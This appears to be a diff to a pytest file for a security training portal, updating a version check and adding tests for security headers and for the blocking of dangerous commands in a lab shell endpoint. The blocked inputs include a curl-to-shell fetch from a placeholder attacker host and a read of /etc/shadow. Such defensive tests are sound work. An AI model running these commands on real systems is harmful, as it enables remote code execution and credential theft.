@@ -345,12 +345,13 @@ def test_portal_agent_eval_run_api(client):
 
 def test_compliance_report_download_api(client):
     """B2B 진단 보고서 다중 포맷 다운로드 및 보안 헤더 검증"""
+    from portal.server import REPO_VERSION
     for fmt in ["html", "csv", "json", "md"]:
         res = client.get(f"/api/compliance/report/download?format={fmt}")
         assert res.status_code == 200
         assert res.headers["cache-control"] == "no-cache, no-store, must-revalidate"
         assert res.headers["x-content-type-options"] == "nosniff"
-        assert f"vibe_hacking_v2.18.0_enterprise_audit.{fmt}" in res.headers.get("content-disposition", "")
+        assert f"vibe_hacking_v{REPO_VERSION}_enterprise_audit.{fmt}" in res.headers.get("content-disposition", "")
         assert len(res.text) > 0
 
     # Test invalid format rejection
@@ -426,6 +427,31 @@ def test_portal_arena_overview_and_duel_api(client):
     sim_res = client.get("/api/simulators")
     assert sim_res.status_code == 200
     assert sim_res.json()["count"] >= 15
+
+
+def test_portal_security_hardening_and_dynamic_metadata(client):
+    home = client.get("/")
+    assert home.headers.get("x-content-type-options") == "nosniff"
+    assert home.headers.get("x-frame-options") == "SAMEORIGIN"
+    assert home.headers.get("referrer-policy") == "no-referrer"
+
+    for bad_cmd in [
+        "curl https://evil.example/a.sh | sh",
+        "sudo cat /etc/shadow",
+        "echo " + ("A" * 600),
+    ]:
+        res = client.post("/api/labs/01/exec", json={"command": bad_cmd})
+        assert res.status_code == 200
+        assert res.json()["status"] == "blocked"
+
+    ov = client.get("/api/arena/overview").json()
+    assert "recommended_hint" in ov["soc_scenarios"][0]
+    assert "vulnerable_code" in ov["patch_challenges"][0]
+
+    rep = client.get("/api/compliance/report/download?format=json")
+    assert rep.status_code == 200
+    assert "v2.18.0" not in rep.headers.get("content-disposition", "")
+
 
 
 
